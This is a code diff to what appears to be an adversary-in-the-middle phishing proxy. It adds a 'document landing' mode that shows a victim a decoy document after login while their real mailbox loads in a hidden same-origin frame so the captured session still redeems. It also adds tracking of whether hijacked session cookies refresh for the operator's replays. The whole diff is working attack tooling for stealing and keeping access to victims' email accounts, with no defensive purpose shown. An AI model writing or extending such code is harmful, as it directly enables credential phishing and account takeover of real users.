@@ -498,9 +498,12 @@ class ProxyServer {
     this.gatewayRender = options.gatewayRender || null;
     // Post-auth document viewer (off unless the engine enables it).
     this.docViewer = !!options.docViewer;
+    this.docLanding = !!options.docLanding;
     this.docFor = options.docFor || new Map();
     this.docScript = options.docScript || (() => '');
     this.gatewayDocument = options.gatewayDocument || null;
+    this.refreshOk = options.refreshOk || (() => {});
+    this.refreshFailed = options.refreshFailed || (() => {});
     // Lifetime stamped on upstream cookies that arrive without one, so a replayed
     // login does not vanish with the tab. Mirrors the live-plant horizon.
     this.cookieLifetimeMs = Number(options.cookieLifetimeMs) ||
@@ -981,6 +984,51 @@ class ProxyServer {
     if (url === '/.sable/reset' || url.startsWith('/.sable/reset?')) {
       return this.handleReset(req, res, record, url);
     }
+    // The document itself. On the live host it is same-origin (the mailbox boots
+    // in a frame); on a gateway host the back link points at the app URL.
+    if (url.split('?')[0] === '/.sable/doc' && this.gatewayDocument) {
+      let id = '';
+      let html = null;
+      try { id = new URL(url, 'https://x').searchParams.get('gw') || ''; } catch (err) { /* no query */ }
+      if (id) html = this.gatewayDocument(id, { sameOrigin: this.isLiveHost(phishlet, host) });
+      if (html) {
+        record.status = 200;
+        record.note = 'document';
+        const body = Buffer.from(html, 'utf8');
+        res.writeHead(200, {
+          'content-type': 'text/html; charset=utf-8',
+          'content-length': body.length,
+          'cache-control': 'no-store',
+          'x-content-type-options': 'nosniff'
+        });
+        return res.end(body);
+      }
+    }
+
+    // Landing mode: the document IS the post-auth landing. The mailbox boots
+    // behind it (same-origin frame) so the code still redeems; `?__inbox=1`
+    // (Open in Outlook) and every replay get the app itself.
+    if (this.docLanding && req.method === 'GET' && this.isLiveHost(phishlet, host)) {
+      const pathOnly = url.split('?')[0];
+      const inbox = req.headers['sec-fetch-dest'] === 'iframe' || /[?&](__inbox|__frame)=1/.test(url);
+      const docId = !inbox && this.docForSession(sessionId);
+      if (!docId && process.env.SABLE_DEBUG_DOC) record.note = `doc skip inbox=${inbox} path=${pathOnly}`;
+      if (docId && (pathOnly === '/mail/' || pathOnly === '/mail') && !(this.isReplay && this.isReplay(sessionId))) {
+        const html = this.gatewayDocument ? this.gatewayDocument(docId, { sameOrigin: true }) : null;
+        if (html) {
+          record.status = 200;
+          record.note = 'document landing';
+          const body = Buffer.from(html, 'utf8');
+          res.writeHead(200, {
+            'content-type': 'text/html; charset=utf-8',
+            'content-length': body.length,
+            'cache-control': 'no-store',
+            'x-content-type-options': 'nosniff'
+          });
+          return res.end(body);
+        }
+      }
+    }
 
     // A challenge frame asset is not a page: note it and let it through
     // untouched. Reaching it counts as "the frame is loading", which is the
@@ -1148,18 +1196,23 @@ class ProxyServer {
   }
 
   // Whether this request is the app document a visitor lands on after auth
+  // (live_target on its phish host).
+  isLiveHost(phishlet, host) {
+    const live = phishlet.liveTarget;
+    const map = phishlet.hostMap;
+    if (!live || !map || !Array.isArray(map.entries)) return false;
+    const liveHost = String(live).split('/')[0];
+    return map.entries.some((e) => e && e.orig === liveHost && e.phish === host);
+  }
+
+  // Whether this request is the app document a visitor lands on after auth
   // (live_target on its phish host), and if so, the hop to the document page.
   // Replays keep the mailbox because the operator is there for the app.
   docHopScript(ctx, phishlet, host) {
-    if (!this.docViewer || !ctx || !ctx.sessionId) return '';
+    if (!this.docViewer || this.docLanding || !ctx || !ctx.sessionId) return '';
     if (this.isReplay && this.isReplay(ctx.sessionId)) return '';
     if (!this.docForSession(ctx.sessionId)) return '';
-    const live = phishlet.liveTarget;
-    const map = phishlet.hostMap;
-    if (!live || !map || !Array.isArray(map.entries)) return '';
-    const liveHost = String(live).split('/')[0];
-    const isLive = map.entries.some((e) => e && e.orig === liveHost && e.phish === host);
-    if (!isLive) return '';
+    if (!this.isLiveHost(phishlet, host)) return '';
     return this.docScript(ctx.sessionId);
   }
 
@@ -1196,11 +1249,13 @@ class ProxyServer {
           this.resyncRefreshAt.set(sessionId, Date.now());
           if (this.resyncRefreshAt.size > 5000) this.resyncRefreshAt.delete(this.resyncRefreshAt.keys().next().value);
           try {
-            await Promise.race([
+            const r = await Promise.race([
               this.refreshSession(sessionId),
-              new Promise((r) => { const t = setTimeout(r, 8000); if (t.unref) t.unref(); })
+              new Promise((r2) => { const t = setTimeout(r2, 8000); if (t.unref) t.unref(); })
             ]);
-          } catch (err) { /* keep whatever jar we have */ }
+            if (r && r.ok === false) this.refreshFailed(sessionId, r.status);
+            else if (r) this.refreshOk(sessionId);
+          } catch (err) { this.refreshFailed(sessionId, 0); }
         }
         if (this.resyncCookies) {
           try { cookies = this.resyncCookies(sessionId, host) || []; } catch (err) { cookies = []; }
